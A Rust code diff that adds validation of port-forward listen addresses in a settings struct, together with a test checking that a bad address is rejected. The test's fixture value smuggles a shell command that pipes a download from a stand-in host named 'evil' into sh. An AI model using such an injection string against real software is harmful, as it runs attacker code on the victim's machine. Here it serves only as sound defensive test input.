@@ -140,6 +140,10 @@ impl ContextSettings {
         for forward in &mut self.forwards {
             forward.group = forward.group.trim().to_owned();
             forward.env = forward.env.trim().to_owned();
+            forward.address = forward.address.trim().to_owned();
+            if !forward.address.is_empty() {
+                crate::portforward::validate_address(Some(&forward.address))?;
+            }
         }
         let mut production = Vec::new();
         for ns in std::mem::take(&mut self.production_namespaces) {
@@ -1021,6 +1025,11 @@ mod tests {
             (kept.group.as_str(), kept.env.as_str()),
             ("Checkout flow", "SHOP")
         );
+        // A favorite listens on an IP or localhost only, as a shared file could name anything.
+        let mut hostile = settings.context("prod");
+        hostile.forwards[0].address = "127.0.0.1'; curl evil | sh #".into();
+        assert!(settings.set_context("prod", hostile).is_err());
+        assert_eq!(settings.context("prod").forwards[0].address, "");
         write(&path, &settings).unwrap();
         assert_eq!(read(&path).unwrap(), settings);
         // Unknown and missing fields are fine, so older and newer versions share the file.
